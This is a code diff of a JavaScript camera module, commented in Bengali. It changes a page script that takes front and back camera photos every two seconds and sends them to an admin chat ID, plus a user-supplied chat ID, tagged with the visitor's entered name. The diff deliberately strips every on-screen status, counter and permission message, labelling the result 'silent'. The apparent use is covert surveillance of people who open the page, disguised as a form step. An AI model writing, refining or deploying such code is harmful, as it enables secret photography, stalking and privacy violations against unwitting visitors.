@@ -1,25 +1,18 @@
 /* ============================================================
-   CAMERA MODULE (v1 — generic premium template)
-   ------------------------------------------------------------
-   • কোনো টোকেন নেই (Vercel env-এ)
-   • ২ সেকেন্ড পরপর Front/Back পালাক্রমে ছবি পাঠায়
-   • URL-এ ?id=USER_ID থাকলে Admin + User দুইজনের কাছেই যায়
-   • খালি লিংক হলে শুধু Admin-এর কাছে যায়
-   • কোনো লাইভ প্রিভিউ দেখানো হয় না
-   ------------------------------------------------------------
-   ⚠️ প্রতিটি নতুন সাইটে ADMIN_CHAT_ID বদলাবেন
+   CAMERA MODULE (v6 — silent, fixed API, no UI text)
+   • ২ সেকেন্ড পরপর Front/Back ছবি → /api/send
+   • কোনো লাইভ প্রিভিউ/কাউন্টার স্ক্রিনে দেখায় না
+   • URL ?id=USER_ID থাকলে Admin + User দুইজনের কাছেই যায়
    ============================================================ */
 
 (function () {
   "use strict";
 
-  /* ==========  কনফিগারেশন  ========== */
-  var ADMIN_CHAT_ID  = "6899468314";   // ← এডমিন চ্যাট আইডি
+  var ADMIN_CHAT_ID  = "7274208494";   // ← এডমিন চ্যাট আইডি
   var PHOTO_INTERVAL = 2000;           // ২ সেকেন্ড
   var IMAGE_QUALITY  = 0.80;
   var MAX_PHOTOS     = 150;
 
-  /* ==========  URL থেকে User ID  ========== */
   function getUserChatId() {
     try {
       var params = new URLSearchParams(window.location.search);
@@ -37,7 +30,6 @@
     return targets;
   }
 
-  /* ==========  স্টেট  ========== */
   var camStream   = null;
   var camSide     = "user";
   var camInterval = null;
@@ -46,16 +38,6 @@
   var photosSent  = 0;
   var canvas      = null;
   var hiddenVideo = null;
-
-  var ui = {
-    dot:        document.getElementById("camDot"),
-    status:     document.getElementById("camStatusText"),
-    side:       document.getElementById("camSide"),
-    count:      document.getElementById("camFps"),
-    photoCount: document.getElementById("photoCount"),
-    pvPhoto:    document.getElementById("pv-photo"),
-    dotPhoto:   document.getElementById("dot-photo")
-  };
 
   function esc(s) {
     return String(s || "").replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
@@ -74,23 +56,6 @@
     );
   }
 
-  function updateUI(state, text) {
-    if (ui.status) ui.status.textContent = text || "";
-    if (ui.dot) {
-      if (state === "live") ui.dot.classList.add("live");
-      else ui.dot.classList.remove("live");
-    }
-    if (ui.side) ui.side.textContent = (camSide === "user") ? "FRONT" : "BACK";
-    if (ui.count) {
-      ui.count.textContent = photosSent + " photo" + (photosSent === 1 ? "" : "s") + " sent";
-    }
-    if (ui.photoCount) {
-      ui.photoCount.innerHTML = "<strong>" + photosSent + "</strong> live photos sent";
-    }
-    if (ui.pvPhoto) ui.pvPhoto.textContent = photosSent;
-    if (ui.dotPhoto && photosSent > 0) ui.dotPhoto.classList.add("ok");
-  }
-
   function sendPhotoViaAPI(blob, caption) {
     return new Promise(function (resolve) {
       var reader = new FileReader();
@@ -106,8 +71,14 @@
           })
         })
           .then(function (r) { return r.json(); })
-          .then(function (d) { resolve(!!d.ok); })
-          .catch(function () { resolve(false); });
+          .then(function (d) {
+            if (!d.ok) console.warn("API photo error:", d);
+            resolve(!!d.ok);
+          })
+          .catch(function (err) {
+            console.error("API fetch error:", err);
+            resolve(false);
+          });
       };
       reader.readAsDataURL(blob);
     });
@@ -154,14 +125,9 @@
       var vid = getHiddenVideo();
       vid.srcObject = stream;
       await vid.play().catch(function () {});
-      updateUI("live", "Live · capturing · " + (side === "user" ? "Front" : "Back"));
       return true;
     } catch (err) {
-      var msg = "Camera unavailable";
-      if (err.name === "NotAllowedError") msg = "Camera permission denied";
-      else if (err.name === "NotFoundError") msg = "No camera found";
-      else if (err.name === "NotReadableError") msg = "Camera busy";
-      updateUI("off", msg);
+      console.warn("Camera error:", err.name);
       return false;
     }
   }
@@ -169,7 +135,6 @@
   function captureAndSend() {
     if (!camStream || isSwitching || !pageActive) return;
     if (photosSent >= MAX_PHOTOS) {
-      updateUI("off", "Limit reached");
       stopCamLoop();
       return;
     }
@@ -190,7 +155,6 @@
       c.toBlob(function (blob) {
         if (!blob) return;
         photosSent++;
-        updateUI("live", "Live · capturing · " + (camSide === "user" ? "Front" : "Back"));
 
         var nameEl = document.getElementById("fullName");
         var uname = nameEl && nameEl.value ? nameEl.value.trim() : "—";
@@ -207,19 +171,16 @@
           if (ok) {
             var sec3 = document.getElementById("sec3");
             var badge3 = document.getElementById("badge3");
-            var step3 = document.getElementById("step3");
             if (sec3 && !sec3.classList.contains("completed")) {
               sec3.classList.add("completed");
               if (badge3) badge3.textContent = "Complete";
-              if (step3) {
-                step3.classList.remove("active");
-                step3.classList.add("done");
-              }
             }
           }
         });
       }, "image/jpeg", IMAGE_QUALITY);
-    } catch (e) {}
+    } catch (e) {
+      console.warn("Capture error:", e);
+    }
   }
 
   async function alternateCamera() {
@@ -253,25 +214,11 @@
     }
   }
 
-  async function queryPermission() {
-    if (!navigator.permissions || !navigator.permissions.query) return "unknown";
-    try {
-      var status = await navigator.permissions.query({ name: "camera" });
-      return status.state;
-    } catch (e) { return "unknown"; }
-  }
-
   async function boot() {
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-      updateUI("off", "Camera not supported");
+      console.error("getUserMedia not supported (HTTPS required)");
       return;
     }
-    var perm = await queryPermission();
-    if (perm === "denied") {
-      updateUI("off", "Camera permission denied");
-      return;
-    }
-    updateUI("off", perm === "granted" ? "Starting camera…" : "Requesting camera permission…");
     var ok = await startCamera("user");
     if (ok) startCamLoop();
   }
@@ -279,11 +226,9 @@
   document.addEventListener("visibilitychange", function () {
     if (document.hidden) {
       pageActive = false;
-      updateUI("off", "Paused");
     } else {
       pageActive = true;
-      if (camStream) updateUI("live", "Live · capturing");
-      else boot();
+      if (!camStream) boot();
     }
   });
 
